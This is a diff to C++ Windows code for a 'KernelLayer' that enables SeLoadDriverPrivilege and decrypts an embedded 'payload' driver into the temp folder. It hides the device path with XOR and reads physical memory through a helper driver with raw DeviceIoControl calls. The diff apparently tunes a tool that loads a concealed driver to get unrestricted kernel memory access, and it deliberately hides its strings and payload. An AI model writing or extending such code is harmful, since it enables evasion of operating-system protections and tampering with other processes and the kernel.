@@ -89,6 +89,18 @@ static KernelCompat CheckKernelCompat() {
 static bool IsKernelVa(uint64_t va) { return (va >> 48) == 0xFFFF && va != 0xFFFFFFFFFFFFFFFFULL; }
 static bool IsPoolVa(uint64_t va) { return va >= 0xFFFF800000000000ULL && va < 0xFFFFF00000000000ULL; }
 
+// The helper's create handler requires the caller to hold SeLoadDriverPrivilege (enabled, not just present).
+static void EnableLoadDriverPriv() {
+    HANDLE tok = nullptr;
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &tok)) return;
+    LUID luid{};
+    if (LookupPrivilegeValueW(nullptr, L"SeLoadDriverPrivilege", &luid)) {
+        TOKEN_PRIVILEGES tp{}; tp.PrivilegeCount = 1; tp.Privileges[0].Luid = luid; tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+        AdjustTokenPrivileges(tok, FALSE, &tp, sizeof(tp), nullptr, nullptr);
+    }
+    CloseHandle(tok);
+}
+
 // device path built at runtime (never stored as plain text)
 static std::wstring XorW(const uint8_t* e, int n) {
     std::wstring w; w.resize(n);
@@ -193,6 +205,7 @@ struct KernelLayer {
     uint64_t ntBase = 0;
     uint32_t lastCode = 0;
     int mapsSinceRestart = 0;
+    int restartEvery = 0x40000000;   // regular refresh disabled: the helper maps/unmaps each request
     int restarts = 0;
     bool rangesTried = false;
     std::vector<PhysRange> ranges;
@@ -221,6 +234,7 @@ struct KernelLayer {
     bool Load() {
         lastCode = 0; diag.clear();
         Trace(L"driver: load begin");
+        EnableLoadDriverPriv();
         std::vector<uint8_t> img;
         if (!LoadPayload(img)) { lastCode = 0xE001; Trace(L"driver: payload decrypt failed"); return false; }
         wchar_t tb[MAX_PATH]; DWORD tn = GetTempPathW(MAX_PATH, tb);
@@ -357,7 +371,7 @@ struct KernelLayer {
     // refreshes the helper after 32 mappings (its internal mapping cache is finite) and on failure.
     bool ReadChunk(uint64_t pa, void* dst, uint32_t n) {
         for (int attempt = 0; attempt < 2; attempt++) {
-            if (dev == INVALID_HANDLE_VALUE || mapsSinceRestart >= 32) { if (!RestartDriver() && dev == INVALID_HANDLE_VALUE) return false; }
+            if (dev == INVALID_HANDLE_VALUE || mapsSinceRestart >= restartEvery) { if (!RestartDriver() && dev == INVALID_HANDLE_VALUE) return false; }
             bool ok = false;
             if (n >= 0x400 && n <= 0xFFFC00) ok = RawRead13(pa, dst, n);
             if (!ok && n <= 0x40000) ok = RawRead10(pa, dst, n);
@@ -406,7 +420,7 @@ struct KernelLayer {
             *(uint32_t*)(e + 8) = v;
         }
         for (int attempt = 0; attempt < 2; attempt++) {
-            if (dev == INVALID_HANDLE_VALUE || mapsSinceRestart >= 32) { if (!RestartDriver() && dev == INVALID_HANDLE_VALUE) return false; }
+            if (dev == INVALID_HANDLE_VALUE || mapsSinceRestart >= restartEvery) { if (!RestartDriver() && dev == INVALID_HANDLE_VALUE) return false; }
             DWORD ret = 0;
             BOOL ok = DeviceIoControl(dev, 0x14, in.data(), (DWORD)inlen, ob.data(), (DWORD)inlen, &ret, nullptr);
             mapsSinceRestart++;
